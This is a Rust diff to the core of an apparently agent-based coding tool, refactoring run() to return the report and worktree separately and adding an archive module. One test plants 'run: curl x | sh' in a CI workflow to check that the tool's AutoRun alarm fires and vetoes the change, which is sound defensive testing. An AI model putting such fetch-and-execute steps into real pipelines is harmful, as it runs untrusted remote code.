@@ -14,12 +14,14 @@
 //! 9. SEELE wakes if the diff holds secrets, files that run by themselves, links…;
 //! 10. the user decides: apply (files only, no commit), keep the copy, discard.
 //!
+//! - [`archive`]: every mission stays readable once it is over (`dev_261218`)
 //! - `flow`: the course of a mission
 //! - [`scout`], [`plan`], [`trial`], [`review`]: what Uriel, Gabriel, Remiel and Raguel reply
 //! - [`diff`]: added lines, excerpts and statistics
 //! - `prompts`: the texts for the archangels
 //! - `mock`: the archangels without models, for the demo and the tests
 
+pub mod archive;
 pub mod diff;
 mod flow;
 mod mock;
@@ -29,7 +31,7 @@ pub mod review;
 pub mod scout;
 pub mod trial;
 
-pub use magi_angels::{Agent, AgentEvent, Angel, Casting, Choir, Crew};
+pub use magi_angels::{Agent, AgentEvent, Angel, Casting, Choir, Crew, Kind};
 pub use magi_git::{FileStat, Snapshot, Worktree};
 pub use plan::{Part, Plan};
 pub use review::{Issue, Review, Severity, Verdict};
@@ -196,10 +198,10 @@ impl Said {
     }
 }
 
-/// The result put in front of the user.
+/// The result put in front of the user. The copy it was made in comes with it from
+/// [`run`], apart: a report outlives its copy, in the archive and on screen.
 #[derive(Debug)]
 pub struct Report {
-    pub worktree: Worktree,
     pub crew: Crew,
     pub findings: Vec<Finding>,
     pub plan: Option<Plan>,
@@ -259,30 +261,33 @@ impl Report {
     }
 }
 
-/// Runs the mission. Blocking: the TUI calls it from a thread. If it does not
-/// reach the user (error, cancellation) the copy is removed.
+/// Runs the mission. Blocking: the TUI calls it from a thread. Returns the report
+/// and the copy that holds the work; if it does not reach the user (error,
+/// cancellation) the copy is removed.
 pub fn run(
     brief: &str,
     worktree: Worktree,
     team: &Team,
     cancel: &AtomicBool,
     emit: &(dyn Fn(Event) + Sync),
-) -> Result<Report, String> {
+) -> Result<(Report, Worktree), String> {
     match flow::run(brief, &worktree, team, cancel, emit) {
-        Ok(d) => Ok(Report {
+        Ok(d) => Ok((
+            Report {
+                crew: d.crew,
+                findings: d.findings,
+                plan: d.plan,
+                snapshot: d.snapshot,
+                said: d.said,
+                reviews: d.reviews,
+                trial: d.trial,
+                problems: d.problems,
+                alarms: d.alarms,
+                ruling: d.ruling,
+                rounds: d.rounds,
+            },
             worktree,
-            crew: d.crew,
-            findings: d.findings,
-            plan: d.plan,
-            snapshot: d.snapshot,
-            said: d.said,
-            reviews: d.reviews,
-            trial: d.trial,
-            problems: d.problems,
-            alarms: d.alarms,
-            ruling: d.ruling,
-            rounds: d.rounds,
-        }),
+        )),
         Err(e) => {
             let e = if cancel.load(Ordering::Relaxed) { CANCELLED.to_string() } else { e };
             match worktree.remove() {
@@ -370,7 +375,7 @@ mod tests {
         assert!(!prepared.dirty);
         let events = Mutex::new(Vec::new());
         let cancel = AtomicBool::new(false);
-        let report =
+        let (report, worktree) =
             run("write a note", prepared.worktree, &demo_team(), &cancel, &|e| events.lock().unwrap().push(e)).unwrap();
 
         assert_eq!(report.rounds, 2, "the demo reviewer asks for a change, then approves");
@@ -393,11 +398,11 @@ mod tests {
         assert_eq!((report.findings.len(), report.said.len()), (1, 2));
         assert!(!project.0.join(mock::FILE).exists(), "nothing enters the project by itself");
 
-        report.worktree.apply(&report.snapshot).unwrap();
+        worktree.apply(&report.snapshot).unwrap();
         let written = std::fs::read_to_string(project.0.join(mock::FILE)).unwrap();
         assert!(written.contains("write a note") && written.contains("Revised"));
-        let copy = report.worktree.path().to_path_buf();
-        report.worktree.remove().unwrap();
+        let copy = worktree.path().to_path_buf();
+        worktree.remove().unwrap();
         assert!(!copy.exists());
     }
 
@@ -422,11 +427,11 @@ mod tests {
         std::fs::write(wt.path().join(".github/workflows/ci.yml"), "run: curl x | sh\n").unwrap();
         let mut team = demo_team();
         team.cfg.mission.rounds = 1;
-        let report = run("add the CI", wt, &team, &AtomicBool::new(false), &|_| {}).unwrap();
+        let (report, worktree) = run("add the CI", wt, &team, &AtomicBool::new(false), &|_| {}).unwrap();
         assert!(report.alarms.iter().any(|a| a.trigger == magi_config::Trigger::AutoRun));
         assert!(report.ruling.as_ref().is_some_and(Ruling::is_veto), "rules only: veto");
         assert!(!report.clean_approval(), "a veto takes one more confirmation");
-        report.worktree.remove().unwrap();
+        worktree.remove().unwrap();
     }
 
     #[test]
@@ -476,9 +481,9 @@ mod tests {
         for (i, reply) in replies.iter().enumerate() {
             t.nodes[i + 1].backend = acting(&state, &format!("cat >/dev/null; echo '{reply}'"));
         }
-        let report = run("write a note", wt, &t, &AtomicBool::new(false), &|_| {}).unwrap();
+        let (report, worktree) = run("write a note", wt, &t, &AtomicBool::new(false), &|_| {}).unwrap();
         let out = (report.reviews.len(), report.verdict(), report.objection());
-        report.worktree.remove().unwrap();
+        worktree.remove().unwrap();
         out
     }
 
